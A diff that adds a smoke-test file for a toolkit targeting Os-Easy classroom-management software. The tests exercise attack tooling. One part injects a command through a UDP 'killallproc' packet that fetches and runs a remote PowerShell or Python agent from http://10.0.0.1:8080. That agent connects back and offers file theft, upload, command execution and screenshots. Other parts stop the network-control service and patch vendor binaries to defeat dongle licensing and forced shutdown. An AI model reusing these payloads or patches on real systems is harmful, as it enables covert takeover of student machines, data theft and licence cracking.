@@ -1,0 +1,1063 @@
+# -*- coding: utf-8 -*-
+"""端到端自检：语法(3.8)、导入、协议字节、目录数据、补丁校验、9003/9030/8045 回环。
+
+运行: python3 tests/smoke.py [--fast]
+"""
+from __future__ import annotations
+
+import ast
+import os
+import socket
+import subprocess
+import sys
+import threading
+import time
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+sys.path.insert(0, ROOT)
+SAMPLE = os.environ.get("OSESAMPLE", "/opt/dockers/ghidra/ghidra/samples/os-easy")
+
+failures = []
+
+
+def check(name, fn):
+    try:
+        fn()
+        print("[PASS] %s" % name)
+    except Exception as exc:
+        failures.append((name, exc))
+        print("[FAIL] %s: %s" % (name, exc))
+
+
+def test_py38_syntax():
+    bad = []
+    for base, _dirs, files in os.walk(os.path.join(ROOT, "oseasy_toolkit")):
+        for f in files:
+            if not f.endswith(".py"):
+                continue
+            path = os.path.join(base, f)
+            try:
+                ast.parse(open(path, encoding="utf-8").read(), feature_version=(3, 8))
+            except SyntaxError as exc:
+                bad.append("%s: %s" % (path, exc))
+    if bad:
+        raise AssertionError("; ".join(bad))
+
+
+def test_imports():
+    import oseasy_toolkit.analysis
+    import oseasy_toolkit.capture
+    import oseasy_toolkit.catalog
+    import oseasy_toolkit.cli
+    import oseasy_toolkit.core
+    import oseasy_toolkit.patch
+    import oseasy_toolkit.services
+
+
+def test_protocol():
+    from oseasy_toolkit.core import protocol as P
+    cases = [(0x18, 0, 0, None, P.enable_payload()),
+             (0x1F4, 0, 0, None, P.policy_payload()),
+             (0x2D, 0, 0, None, P.config_payload()),
+             (0x59, 64, 0, 0, b"")]
+    for cmd, f1, f2, f3, payload in cases:
+        wire = P.build_frame(cmd, f1, f2, f3, payload)
+        frames, rest = P.parse_frames(wire)
+        assert not rest
+        got = frames[0]
+        assert got[0] == cmd and got[4] == payload
+        assert len(wire) == 20 + len(payload)
+    pol = P.policy_payload(server_ip="192.168.1.200")
+    assert len(pol) == 140 and pol.endswith(b"\x00")
+    assert len(P.student_identity_payload(ip="1.2.3.4")) > 0
+    assert P.jpeg_size(b"\xff\xd8\xff\xc0\x00\x11\x08\x00\x10\x00\x20" + b"\x00" * 4) == (32, 16)
+
+
+def test_catalogs():
+    from oseasy_toolkit.catalog import lisshelper8045 as L
+    from oseasy_toolkit.catalog import mmpc9030 as M
+    from oseasy_toolkit.services import lisshelper as LS
+    from oseasy_toolkit.services import mmpc9030 as S
+    assert len(M.COMMANDS) == 19 and len(L.COMMANDS) == 6
+    for cmd in M.COMMANDS:
+        obj = S.build_payload(cmd, {f[0]: f[1] for f in cmd["fields"] if f[1] is not None})
+        ok, size, _msg = S.check_payload(obj)
+        assert ok and size <= S.MAX_PAYLOAD
+    for cmd in L.COMMANDS:
+        obj = LS.build_payload(cmd, {})
+        assert obj["type"] == cmd["type"]
+
+
+def test_patch_tables():
+    from oseasy_toolkit.patch import tables, verify
+    assert len(tables.MEM_PATCHES) >= 9
+    assert len(tables.EXTRA_TARGETS) >= 10
+    if not os.path.isdir(SAMPLE):
+        print("  (samples 缺失，跳过真实样本校验)")
+        return
+    rep = verify.report(SAMPLE)
+    for row in rep["solutions"]:
+        assert row["state"] != "文件缺失", row
+        assert row.get("md5_match") is not False, row
+    assert rep["mmpc"]["md5_match"] is True
+    for row in rep["extra"]:
+        assert row["state"] != "文件缺失", row
+
+
+def test_crypto():
+    from oseasy_toolkit.patch.crypto import Des, decrypt, encrypt
+    ct = Des(bytes.fromhex("133457799BBCDFF1")).ecb(bytes.fromhex("0123456789ABCDEF"))
+    assert ct.hex().upper() == "85E813540F0AB405"
+    pp = "1e7b44beea882d13" * 4
+    blob = bytes.fromhex(encrypt(b"12345678", pp))
+    assert len(blob) == 48 and decrypt(blob, pp) == b"12345678"
+
+
+def test_broadcast_table():
+    from oseasy_toolkit.patch import broadcast
+    path = os.path.join(SAMPLE, "MultiClient.exe")
+    if not os.path.isfile(path):
+        print("  (MultiClient.exe 缺失，跳过)")
+        return
+    data = bytearray(open(path, "rb").read())
+    for scheme in ("B", "C", "E"):
+        errs = broadcast.verify_points(data, broadcast.SCHEMES[scheme])
+        assert not errs, (scheme, errs)
+    copy = bytearray(data)
+    broadcast.apply_points(copy, broadcast.SCHEMES["E"])
+    errs = broadcast.verify_points(copy, broadcast.SCHEMES["E"])
+    assert not errs
+
+
+def test_9003_loopback():
+    from oseasy_toolkit.services import student as S
+    from oseasy_toolkit.services import teacher as T
+    events = {"in": [], "out": []}
+    srv = T.TeacherServer(
+        T.TeacherOptions(listen="127.0.0.1:0", handshake=True, handshake_gap=0.0,
+                         policy="clear", heartbeat=0, teacher_ip="127.0.0.1"),
+        on_frame=lambda d, c, f1, f2, f3, p, note="": events[d].append(c),
+        on_log=lambda *_a, **_k: None)
+    # 端口 0 不支持，改为固定高位端口
+    srv.stop_evt  # noqa: B018
+    srv = T.TeacherServer(
+        T.TeacherOptions(listen="127.0.0.1:19003", handshake=True, handshake_gap=0.0,
+                         policy="clear", heartbeat=0, teacher_ip="127.0.0.1"),
+        on_frame=lambda d, c, f1, f2, f3, p, note="": events[d].append(c),
+        on_log=lambda *_a, **_k: None)
+    srv.start()
+    try:
+        cli = S.StudentClient(S.StudentOptions(
+            server="127.0.0.1:19003", ip="127.0.0.1", user="tester", pc="LAB",
+            mac="02:00:00:00:00:01", heartbeat=0, allow_exec=False),
+            on_log=lambda *_a, **_k: None)
+        cli.start()
+        deadline = time.time() + 8
+        while time.time() < deadline and not srv.clients:
+            time.sleep(0.05)
+        assert srv.clients, "student did not connect"
+        time.sleep(0.8)
+        assert 0x18 in cli.seen and 0x74 in cli.seen, cli.seen
+        assert 0x1F4 in cli.seen, cli.seen
+        srv.send(0x57, 0, 1, None, __import__("oseasy_toolkit.core.protocol", fromlist=["x"]).path_request_payload("C:\\Windows"))
+        deadline = time.time() + 4
+        while time.time() < deadline and 0x58 not in events["in"]:
+            time.sleep(0.05)
+        assert 0x58 in events["in"], events
+        cli.stop()
+    finally:
+        srv.stop()
+
+
+def _udp_collect(port, count, host="127.0.0.1"):
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.bind((host, port))
+    sock.settimeout(6)
+    out = {"datas": []}
+
+    def run():
+        try:
+            while len(out["datas"]) < count:
+                data, _peer = sock.recvfrom(8192)
+                out["datas"].append(data)
+        except OSError:
+            pass
+        finally:
+            sock.close()
+    th = threading.Thread(target=run, daemon=True)
+    th.start()
+    return out, th
+
+
+def _udp_echo(port, reply, host="127.0.0.1"):
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.bind((host, port))
+    sock.settimeout(6)
+    out = {"data": None}
+
+    def run():
+        try:
+            data, peer = sock.recvfrom(4096)
+            out["data"] = data
+            sock.sendto(reply, peer)
+        except OSError:
+            pass
+        finally:
+            sock.close()
+    th = threading.Thread(target=run, daemon=True)
+    th.start()
+    return out, th
+
+
+def test_9030_loopback():
+    from oseasy_toolkit.services import mmpc9030 as S
+    seen, th = _udp_echo(19030, b"non-vdi")
+    res = S.send_one("127.0.0.1", 19030, {"type": "desktop-type"}, timeout=2, want_reply=True)
+    th.join(6)
+    assert seen["data"], "no payload received"
+    assert b'"type":"desktop-type"' in seen["data"]
+    assert res["replies"] and res["replies"][0]["text"] == "non-vdi"
+
+
+def test_8045_loopback():
+    from oseasy_toolkit.services import lisshelper as LS
+    seen, th = _udp_echo(19045, b"success")
+    res = LS.send_one("127.0.0.1", 19045, {"type": "check-liss-sdk"}, timeout=2, want_reply=True)
+    th.join(6)
+    assert seen["data"] and b'"type":"check-liss-sdk"' in seen["data"]
+    assert res["replies"] and res["replies"][0]["text"] == "success"
+
+
+def test_batch_targets():
+    from oseasy_toolkit.core.net import parse_targets
+    assert parse_targets("10.0.0.1-3, 10.0.0.2") == ["10.0.0.1", "10.0.0.2", "10.0.0.3"]
+    assert parse_targets("10.0.0.9-7") == ["10.0.0.7", "10.0.0.8", "10.0.0.9"]
+    assert parse_targets("10.0.0.1-10.0.0.3; 10.0.0.2") == ["10.0.0.1", "10.0.0.2", "10.0.0.3"]
+    assert parse_targets("pc-01 10.0.0.1") == ["pc-01", "10.0.0.1"]
+    assert parse_targets("10.0.0.1,10.0.0.1") == ["10.0.0.1"]
+
+    from oseasy_toolkit.services import mmpc9030 as S
+    ok1, _t1 = _udp_echo(19031, b"ok", host="127.0.0.1")
+    ok2, _t2 = _udp_echo(19031, b"ok", host="127.0.0.2")
+    rows = S.send_targets(["127.0.0.1", "127.0.0.2"], {"type": "desktop-type"},
+                          timeout=2, want_reply=True, port=19031)
+    assert all(r["replies"] and r["replies"][0]["text"] == "ok" for _h, r in rows), rows
+    assert ok1["data"] and ok2["data"]
+
+    ok3, _t3 = _udp_echo(19032, b"ok", host="127.0.0.1")
+    ok4, _t4 = _udp_echo(19032, b"ok", host="127.0.0.2")
+    env = dict(os.environ)
+    env["PYTHONPATH"] = ROOT
+    proc = subprocess.run(
+        [sys.executable, "-m", "oseasy_toolkit", "mmpc", "--targets",
+         "127.0.0.1,127.0.0.2", "--port", "19032", "--type", "desktop-type",
+         "--reply", "--timeout", "1.5"],
+        cwd=ROOT, env=env, capture_output=True, text=True, timeout=30)
+    assert proc.returncode == 0, (proc.returncode, proc.stdout, proc.stderr)
+    assert "汇总: 2 个目标" in proc.stdout, proc.stdout
+    assert ok3["data"] and ok4["data"]
+
+
+def test_discovery():
+    from oseasy_toolkit.services import discovery as D
+    assert D.expand_cidr("192.168.9.0/30") == ["192.168.9.1", "192.168.9.2"]
+    try:
+        D.expand_cidr("10.0.0.0/16")
+        raise AssertionError("should reject oversized CIDR")
+    except ValueError:
+        pass
+    ok, _t = _udp_echo(19033, b"non-vdi", host="127.0.0.2")
+    rows = D.scan(targets=["127.0.0.2"], mode="os-easy", timeout=1.0, workers=2,
+                  mmpc_port=19033, liss_port=19046, teacher_port=19004)
+    assert ok["data"], "probe not received"
+    assert rows and rows[0]["ip"] == "127.0.0.2", rows
+    assert rows[0]["kind"] == "os-easy" and "9030" in rows[0]["detail"], rows
+    text = D.format_table(rows)
+    assert "127.0.0.2" in text and "Os-Easy" in text and "9030" in text
+
+
+def test_presets():
+    from oseasy_toolkit.catalog import mmpc9030 as M
+    from oseasy_toolkit.services import mmpc9030 as S
+    assert len(M.PRESETS) == 5
+    keys = [p["key"] for p in M.PRESETS]
+    assert keys == ["probe", "exit-student", "restore", "verify-system", "stop-net-control"]
+    stop = M.preset("stop-net-control")
+    assert [s["type"] for s in stop["steps"]] == [
+        "quit-daemon", "kill-deviceControl", "killallproc"]
+    assert stop["steps"][2]["cmd3"] == "sc stop oenetlimit"
+    for p in M.PRESETS:
+        for step in p["steps"]:
+            assert M.get(step["type"]) is not None, step
+
+    sink, th = _udp_collect(19034, 3)
+    rows = S.run_preset(stop, "127.0.0.1", port=19034, timeout=0.5, gap=0.05)
+    th.join(7)
+    assert len(rows) == 3 and len(sink["datas"]) == 3, (rows, sink)
+    import json as _json
+    seen = [_json.loads(d.decode("utf-8"))["type"] for d in sink["datas"]]
+    assert seen == ["quit-daemon", "kill-deviceControl", "killallproc"], seen
+    last = _json.loads(sink["datas"][2].decode("utf-8"))
+    assert last["cmd3"] == "sc stop oenetlimit", last
+
+
+def _own_nodes(owner, ast_mod):
+    """owner 自身作用域的节点（不深入嵌套函数/类）。"""
+    out = []
+    stack = list(ast_mod.iter_child_nodes(owner))
+    while stack:
+        node = stack.pop()
+        out.append(node)
+        if isinstance(node, (ast_mod.FunctionDef, ast_mod.AsyncFunctionDef, ast_mod.ClassDef)):
+            continue
+        stack.extend(ast_mod.iter_child_nodes(node))
+    return out
+
+
+def _import_alias_map(scope, ast_mod, importlib_mod, pkg):
+    """收集 scope 内 from-import 绑定：{本地名: (kind, module)}。"""
+    alias = {}
+    for node in _own_nodes(scope, ast_mod):
+        if not isinstance(node, ast_mod.ImportFrom):
+            continue
+        mod = node.module or ""
+        if node.level:
+            parts = pkg.split(".")
+            keep = len(parts) - (node.level - 1)
+            full = ".".join(parts[:keep] + ([mod] if mod else []))
+        else:
+            full = mod
+        for a in node.names:
+            local = a.asname or a.name
+            try:
+                alias[local] = ("mod", importlib_mod.import_module(full + "." + a.name))
+                continue
+            except Exception:
+                pass
+            try:
+                alias[local] = ("attr", importlib_mod.import_module(full))
+            except Exception:
+                alias[local] = ("?", None)
+    return alias
+
+
+def test_gui_cli_api_surface():
+    """GUI/CLI 调用的模块属性必须真实存在（防止 mem_patch_full 这类缺失）。"""
+    import importlib
+    from oseasy_toolkit.patch import memory
+
+    for name in ("mem_patch_full", "mem_patch_all", "_mem_patch"):
+        assert hasattr(memory, name), "patch.memory 缺少 " + name
+
+    targets = ["cli.py"] + ["gui/" + f for f in sorted(os.listdir(os.path.join(ROOT, "oseasy_toolkit", "gui")))
+                           if f.startswith("tabs_") and f.endswith(".py")]
+    missing = []
+    for rel in targets:
+        path = os.path.join(ROOT, "oseasy_toolkit", rel)
+        pkg = "oseasy_toolkit" + ("." + os.path.dirname(rel).replace("/", ".") if os.path.dirname(rel) else "")
+        tree = ast.parse(open(path, encoding="utf-8").read(), path)
+        # 按作用域解析：同一别名可在不同函数里指向不同模块（如 cli.py 的 S）。
+        global_map = _import_alias_map(tree, ast, importlib, pkg)
+        scopes = [(dict(global_map), tree)]
+        for fn in ast.walk(tree):
+            if isinstance(fn, (ast.FunctionDef, ast.AsyncFunctionDef)):
+                local = _import_alias_map(fn, ast, importlib, pkg)
+                merged = dict(global_map)
+                merged.update(local)
+                scopes.append((merged, fn))
+        for name_map, scope in scopes:
+            for node in _own_nodes(scope, ast):
+                if not isinstance(node, ast.Attribute) or not isinstance(node.value, ast.Name):
+                    continue
+                info = name_map.get(node.value.id)
+                if not info or info[0] != "mod":
+                    continue
+                if not hasattr(info[1], node.attr):
+                    missing.append("%s:%d %s.%s" % (rel, node.lineno,
+                                                    info[1].__name__, node.attr))
+    if missing:
+        raise AssertionError("; ".join(missing))
+
+
+def test_agent_channel():
+    """Agent 通道（脚本/端口/协议）：用假 Agent 覆盖目录、传输、执行与心跳。"""
+    import socket
+    import tempfile
+    sys.path.insert(0, os.path.join(ROOT, "tests"))
+    from fake_agent import FakeAgent
+    from oseasy_toolkit.services import agent as A
+
+    # 脚本与命令
+    script = A.build_agent_script("10.0.0.1", 4444).decode("utf-8")
+    for token in ("STAT", "GETB", "PUTB", "EXEC", "PING", "BYE"):
+        assert token in script, token
+    assert "10.0.0.1" in script and "4444" in script
+    cmd3 = A.build_agent_cmd3("10.0.0.1", 8080)
+    assert "http://10.0.0.1:8080/agent.ps1" in cmd3, cmd3
+
+    # 端口挑选：三个端口互不相同且都能 bind
+    ports = A.pick_ports(18080, 18444)
+    assert len(set(ports.values())) == 3, ports
+    for port in ports.values():
+        s = socket.socket()
+        try:
+            s.bind(("0.0.0.0", port))
+        finally:
+            s.close()
+
+    # 远端路径工具
+    assert A.remote_join(r"C:\a", "b.txt") == r"C:\a\b.txt"
+    assert A.remote_join(r"C:\a", r"D:\x") == r"D:\x"
+    assert A.remote_parent(r"C:\a\b") == r"C:\a"
+    assert A.remote_parent("C:\\") == "C:\\"
+    assert A.split_path(r"C:\Windows\notepad.exe") == (r"C:\Windows", "notepad.exe")
+
+    root = tempfile.mkdtemp()
+    with open(os.path.join(root, "hello.txt"), "wb") as fh:
+        fh.write(b"x" * 70000)
+    os.makedirs(os.path.join(root, "sub"))
+
+    listener = A.AgentListener("127.0.0.1", 0, accept_timeout=5).start()
+    fake = FakeAgent(root).connect("127.0.0.1", listener.port)
+    try:
+        assert listener.wait(5), "假 Agent 未连入"
+        agent = listener.agent
+        assert agent.ping(), "PING 失败"
+        assert agent.info()[0].startswith("lab"), agent.info()
+        assert agent.pwd().startswith("C:"), agent.pwd()
+
+        st = agent.stat(r"C:\hello.txt")
+        assert st["size"] == 70000 and not st["dir"], st
+        assert agent.stat(r"C:\sub")["dir"] is True
+
+        names = [e["name"] for e in agent.ls("C:\\")]
+        assert names == ["sub", "hello.txt"], names
+
+        # 下载（size=None 时自动 stat）
+        local = os.path.join(tempfile.mkdtemp(), "dl.txt")
+        got = agent.download(r"C:\hello.txt", local)
+        assert got == 70000, got
+        assert open(local, "rb").read() == b"x" * 70000
+
+        # 上传
+        up = os.path.join(root, "up.bin")
+        with open(up, "wb") as fh:
+            fh.write(b"y" * 9000)
+        assert agent.put_file(up, r"C:\sub\up.bin") == 9000
+        assert os.path.getsize(os.path.join(root, "sub", "up.bin")) == 9000
+
+        assert "student" in agent.exec_cmd("whoami")
+        assert len(agent.shot()) > 50
+        assert agent.op("MKDIR", r"C:\newdir") == "OK"
+        assert os.path.isdir(os.path.join(root, "newdir"))
+        assert agent.op("RM", r"C:\newdir") == "OK"
+        assert not os.path.exists(os.path.join(root, "newdir"))
+        agent.bye()
+        agent.close()
+    finally:
+        listener.stop()
+        fake.stop()
+
+
+def test_agent_session():
+    """AgentSession：端口自动挑选、服务就绪、可重复停止且不泄漏端口。"""
+    import socket
+    from oseasy_toolkit.services import agent as A
+
+    logs = []
+    sess = A.AgentSession(bind="127.0.0.1", accept_timeout=5,
+                          on_log=lambda t, tag="info": logs.append(t))
+    ports = sess.start("127.0.0.1")
+    try:
+        assert sess.http_port == ports["http"] > 0, ports
+        assert sess.rev_port == ports["rev"] > 0, ports
+        assert sess.exfil_port == ports["exfil"] > 0, ports
+        assert len({ports["http"], ports["exfil"], ports["rev"]}) == 3, ports
+        assert logs and "服务就绪" in logs[-1], logs
+        # 脚本服务真的可访问
+        import urllib.request
+        body = urllib.request.urlopen(
+            "http://127.0.0.1:%d/agent.ps1" % sess.http_port, timeout=5).read()
+        assert b"STAT" in body, body[:80]
+        sess.stop()
+        sess.stop()          # 幂等
+        # 端口已释放：再连应被拒绝
+        for port in (ports["http"], ports["exfil"], ports["rev"]):
+            s = socket.socket()
+            s.settimeout(1.0)
+            try:
+                s.connect(("127.0.0.1", port))
+                raise AssertionError("端口 %d 仍在监听" % port)
+            except (ConnectionRefusedError, socket.timeout, OSError):
+                pass
+            finally:
+                s.close()
+    finally:
+        sess.stop()
+
+
+def test_agent_python_mode():
+    """Python 版 Agent：脚本可执行、cmd3 塞得进 9030 单包、真跑一遍协议。"""
+    import json as _json
+    import subprocess as _sp
+    import tempfile as _tmp
+    from oseasy_toolkit.services import agent as A
+    from oseasy_toolkit.services import agent_py as AP
+
+    src = AP.build_py_script("127.0.0.1", 4444)
+    ast.parse(src.decode("utf-8"), feature_version=(3, 8))
+    text = src.decode("utf-8")
+    assert AP.SRV_TOKEN not in text and AP.PORT_TOKEN not in text, "参数未注入"
+
+    cmd3 = AP.build_py_cmd3("10.13.0.200", 8080)
+    payload = _json.dumps({"type": "killallproc", "cmd1": "", "cmd3": cmd3},
+                          separators=(",", ":"), ensure_ascii=False)
+    assert len(payload.encode("utf-8")) <= 1023, len(payload)
+    assert cmd3.startswith('python -c "') and "py -3" in cmd3 and "python3" in cmd3
+    assert "/agent.py" in cmd3
+    one = AP.build_py_cmd3("10.13.0.200", 8080, interp="py -3")
+    assert one.startswith('py -3 -c "') and "||" not in one
+
+    # 服务端确实按 /agent.py 提供脚本
+    sess = A.AgentSession(bind="127.0.0.1", accept_timeout=8, mode="python")
+    ports = sess.start("127.0.0.1")
+    try:
+        import urllib.request
+        body = urllib.request.urlopen(
+            "http://127.0.0.1:%d%s" % (sess.http_port, sess.script_path), timeout=5).read()
+        assert sess.script_path == "/agent.py", sess.script_path
+        assert b"def main()" in body, body[:80]
+        assert "/agent.py" in sess.cmd3("127.0.0.1")
+    finally:
+        sess.stop()
+
+    # 真跑：把脚本写盘，用当前解释器启动，让它回连
+    root = _tmp.mkdtemp()
+    with open(os.path.join(root, "data.bin"), "wb") as fh:
+        fh.write(b"z" * 40000)
+    os.makedirs(os.path.join(root, "sub"))
+    script_path = os.path.join(_tmp.mkdtemp(), "oe_agent.py")
+    with open(script_path, "wb") as fh:
+        fh.write(AP.build_py_script("127.0.0.1", 0))  # 占位，随后重写
+    listener = A.AgentListener("127.0.0.1", 0, accept_timeout=10).start()
+    with open(script_path, "wb") as fh:
+        fh.write(AP.build_py_script("127.0.0.1", listener.port))
+    proc = _sp.Popen([sys.executable, script_path])
+    try:
+        assert listener.wait(10), "Python Agent 未回连: %s" % listener.error
+        agent = listener.agent
+        assert agent.ping()
+        assert agent.pwd()
+        st = agent.stat(os.path.join(root, "data.bin"))
+        assert st["size"] == 40000, st
+        names = [e["name"] for e in agent.ls(root)]
+        assert names == ["sub", "data.bin"], names
+        local = os.path.join(_tmp.mkdtemp(), "d.bin")
+        assert agent.download(os.path.join(root, "data.bin"), local) == 40000
+        up = os.path.join(_tmp.mkdtemp(), "u.bin")
+        with open(up, "wb") as fh:
+            fh.write(b"q" * 3000)
+        assert agent.put_file(up, os.path.join(root, "sub", "u.bin")) == 3000
+        assert agent.exec_cmd("echo python-agent").strip() == "python-agent"
+        assert agent.op("MKDIR", os.path.join(root, "d1")) == "OK"
+        assert agent.op("RM", os.path.join(root, "d1")) == "OK"
+        agent.bye()
+        agent.close()
+        for _ in range(50):
+            if proc.poll() is not None:
+                break
+            time.sleep(0.05)
+        assert proc.poll() == 0, proc.poll()
+    finally:
+        listener.stop()
+        if proc.poll() is None:
+            proc.kill()
+
+
+def _patch_copy(names):
+    """把样本里指定的文件复制到临时目录，供应用/还原测试使用。"""
+    import shutil
+    import tempfile
+    tmp = tempfile.mkdtemp()
+    for name in names:
+        src = os.path.join(SAMPLE, name)
+        if os.path.isfile(src):
+            shutil.copy2(src, os.path.join(tmp, name))
+    return tmp
+
+
+def test_patch_report_cache():
+    """verify 报告缓存：重复调用命中缓存，文件变化后自动重算。"""
+    from oseasy_toolkit.patch import engine, tables, verify
+
+    verify.invalidate()
+    hits0 = verify.STATS["hits"]
+    rep1 = verify.report(SAMPLE)
+    rep2 = verify.report(SAMPLE)
+    assert verify.STATS["hits"] > hits0, verify.STATS
+    assert rep1 is rep2
+    stat = verify.summary(rep1)
+    assert len(rep1["solutions"]) == len(tables.SOLUTIONS)
+    assert len(rep1["extra"]) == len(tables.EXTRA_TARGETS)
+    assert len(rep1["mem"]) == len(tables.MEM_PATCHES)
+    assert stat["total"] == len(tables.SOLUTIONS) + len(tables.EXTRA_TARGETS) + 1, stat
+    assert rep1["solutions"][0]["desc"], "数据表说明未进入报告"
+    assert "files" in rep1["solutions"][0]
+
+    tmp = _patch_copy(["MainLogic.dll"])
+    sol = next(s for s in tables.SOLUTIONS if s["key"] == "max_connect")
+    rep = verify.report(tmp)
+    row = [r for r in rep["solutions"] if r["key"] == "max_connect"][0]
+    assert row["state"] == "未修改", row["state"]
+    ok, msg = engine.apply_solution(tmp, sol)
+    assert ok, msg
+    rep_after = verify.report(tmp)
+    row2 = [r for r in rep_after["solutions"] if r["key"] == "max_connect"][0]
+    assert row2["state"].startswith("已修改"), row2["state"]
+    assert row2["backup"] is True
+    verify.invalidate(tmp)
+    rep3 = verify.report(tmp)
+    assert rep3 is not rep_after
+
+
+def test_patch_backup_and_restore():
+    """备份列举、从备份还原、回滚接口。"""
+    from oseasy_toolkit.patch import engine, tables, verify
+
+    tmp = _patch_copy(["MainLogic.dll"])
+    sol = next(s for s in tables.SOLUTIONS if s["key"] == "max_connect")
+    ok, msg = engine.apply_solution(tmp, sol)
+    assert ok, msg
+    baks = verify.backup_files(tmp)
+    assert len(baks) == 1 and baks[0]["name"] == "MainLogic.dll.bak", baks
+    assert baks[0]["original_exists"] is True
+    ok, msg = engine.restore_solution(tmp, sol)
+    assert ok, msg
+    rep = verify.report(tmp)
+    row = [r for r in rep["solutions"] if r["key"] == "max_connect"][0]
+    assert row["state"] == "未修改", row["state"]
+    bak = os.path.join(tmp, "MainLogic.dll.bak")
+    target = os.path.join(tmp, "MainLogic.dll")
+    ok, msg = verify.restore_backup(bak, target)
+    assert ok, msg
+    assert os.path.isfile(bak), "回滚不应删除备份"
+    ok, msg = verify.restore_backup(os.path.join(tmp, "nope.bak"), target)
+    assert not ok and "不存在" in msg
+
+
+def test_patch_cli_presets():
+    """CLI 对等：--apply-safe --dry-run / --apply / --backups / --export / --rollback-all。"""
+    import subprocess as _sp
+    from oseasy_toolkit.patch import tables, verify
+
+    tmp = _patch_copy(["MainLogic.dll", "Student.exe"])
+    base = [sys.executable, "-m", "oseasy_toolkit", "patch", "--dir", tmp]
+
+    def run(*args):
+        return _sp.run(base + list(args), cwd=ROOT, capture_output=True, text=True)
+
+    r = run("--apply-safe", "--dry-run")
+    assert r.returncode == 0, r.stderr
+    assert "[dry]" in r.stdout, r.stdout
+    assert "max_connect" in r.stdout
+    assert not os.path.isfile(os.path.join(tmp, "MainLogic.dll.bak")), "dry-run 不应写文件"
+
+    r = run("--apply", "max_connect")
+    assert r.returncode == 0, r.stderr
+    assert "OK" in r.stdout, r.stdout
+    assert os.path.isfile(os.path.join(tmp, "MainLogic.dll.bak"))
+
+    r = run("--backups")
+    assert r.returncode == 0, r.stderr
+    assert "MainLogic.dll.bak" in r.stdout, r.stdout
+
+    r = run("--export", "-")
+    assert r.returncode == 0, r.stderr
+    assert "\"summary\"" in r.stdout and "\"solutions\"" in r.stdout
+
+    r = run("--rollback-all")
+    assert r.returncode == 0, r.stderr
+    rep = verify.report(tmp)
+    row = [x for x in rep["solutions"] if x["key"] == "max_connect"][0]
+    assert row["state"] == "未修改", row["state"]
+
+
+def test_patch_multi_site():
+    """多写入点：⑦/⑨ 各两个站点，锚点在样本中唯一，报告与接口一致。"""
+    from oseasy_toolkit.patch import memory, tables, verify
+
+    expect = {
+        "maxconnect": [(0x9F520, "0f8da6000000", "909090909090"),
+                       (0x9E22B, "7560", "eb74")],
+        "noshutdown": [(0xA9660, "558bec", "31c0c3"),
+                       (0xA9784, "e847ddffff", "9090909090")],
+    }
+    sample_files = {"maxconnect": "MainLogic.dll", "noshutdown": "Student.exe"}
+    for key, want in expect.items():
+        spec = next(m for m in tables.MEM_PATCHES if m["key"] == key)
+        sites = memory.sites_of(spec)
+        assert len(sites) == len(want), (key, len(sites))
+        data = open(os.path.join(SAMPLE, sample_files[key]), "rb").read()
+        for site, (rva, orig, new) in zip(sites, want):
+            assert site["rva"] == rva, (key, hex(site["rva"]))
+            assert site["orig"].hex() == orig, (key, site["orig"].hex())
+            assert site["new"].hex() == new, (key, site["new"].hex())
+            assert data.count(site["anchor"]) == 1, (key, hex(rva), data.count(site["anchor"]))
+            # 锚点偏移处应正好是 orig
+            anchor_at = data.find(site["anchor"])
+            off = site["anchor_off"]
+            assert data[anchor_at + off:anchor_at + off + len(site["orig"])].hex() == orig
+
+    # 单点旧规格仍然只有 1 个站点
+    mmpc = next(m for m in tables.MEM_PATCHES if m["key"] == "mmpc")
+    assert len(memory.sites_of(mmpc)) == 1
+
+    # 报告里每个内存补丁都带 site_count
+    rep = verify.report(SAMPLE)
+    rows = dict((m["key"], m) for m in rep["mem"])
+    assert rows["maxconnect"]["site_count"] == 2
+    assert rows["noshutdown"]["site_count"] == 2
+    assert rows["mmpc"]["site_count"] == 1
+    for row in rep["mem"]:
+        assert len(row["sites"]) == row["site_count"]
+
+    # 文件 patch：⑨ 追加了 shutdown.exe 调用点
+    tgt = next(t for t in tables.EXTRA_TARGETS if t["key"] == "noshutdown")
+    points = tgt["files"][0]["points"]
+    assert len(points) == 2, [p["label"] for p in points]
+    second = [p for p in points if p["label"].startswith("shutdown.exe")][0]
+    assert second["anchor"].hex() == "68c87c5800e847ddffff"
+    assert second["orig"].hex() == "e847ddffff"
+    assert second["new"].hex() == "9090909090"
+    assert open(os.path.join(SAMPLE, "Student.exe"), "rb").read().count(second["anchor"]) == 1
+
+
+def test_dongle_patch_sites():
+    """加密狗补丁：回调指针与自杀点的锚点、字节、桩地址。"""
+    from oseasy_toolkit.patch import memory, tables, verify
+
+    teacher = open(os.path.join(SAMPLE, "Teacher.exe"), "rb").read()
+
+    # 文件补丁表里应包含两个新方案
+    by_key = dict((s["key"], s) for s in tables.SOLUTIONS)
+    assert "dog_callback_stub" in by_key, sorted(by_key)
+    assert "dog_no_selfkill" in by_key, sorted(by_key)
+
+    cb = by_key["dog_callback_stub"]
+    assert cb["target"] == "Teacher.exe"
+    assert teacher.count(cb["anchor"]) == 1, "回调锚点不唯一"
+    at = teacher.find(cb["anchor"])
+    off = cb["anchor_off"]
+    assert teacher[at + off:at + off + len(cb["orig"])] == cb["orig"]
+    # 新指针应指向文件里已有的 xor eax,eax; ret 桩
+    import struct as _st
+    new_ptr = _st.unpack("<I", cb["new"])[0]
+    e = _st.unpack_from("<I", teacher, 0x3C)[0]
+    nsec = _st.unpack_from("<H", teacher, e + 6)[0]
+    optsz = _st.unpack_from("<H", teacher, e + 20)[0]
+    base = 0x400000
+    secs = []
+    for i in range(nsec):
+        o = e + 24 + optsz + i * 40
+        vsize, va, rawsize, rawptr = _st.unpack_from("<IIII", teacher, o + 8)
+        secs.append((va, vsize, rawptr, rawsize))
+    rva = new_ptr - base
+    stub_off = None
+    for va, vsize, rawptr, rawsize in secs:
+        if va <= rva < va + max(vsize, rawsize):
+            stub_off = rawptr + (rva - va)
+            break
+    assert stub_off is not None, "桩地址未映射"
+    assert teacher[stub_off:stub_off + 3] == b"\x33\xc0\xc3", teacher[stub_off:stub_off + 3].hex()
+
+    sk = by_key["dog_no_selfkill"]
+    assert teacher.count(sk["anchor"]) == 1, "自杀点锚点不唯一"
+    at2 = teacher.find(sk["anchor"])
+    assert teacher[at2 + sk["anchor_off"]:at2 + sk["anchor_off"] + len(sk["orig"])] == sk["orig"]
+
+    # 内存补丁：⑱/⑲ 的 rva 与 orig 必须与文件偏移一致
+    mem = dict((m["key"], m) for m in tables.MEM_PATCHES)
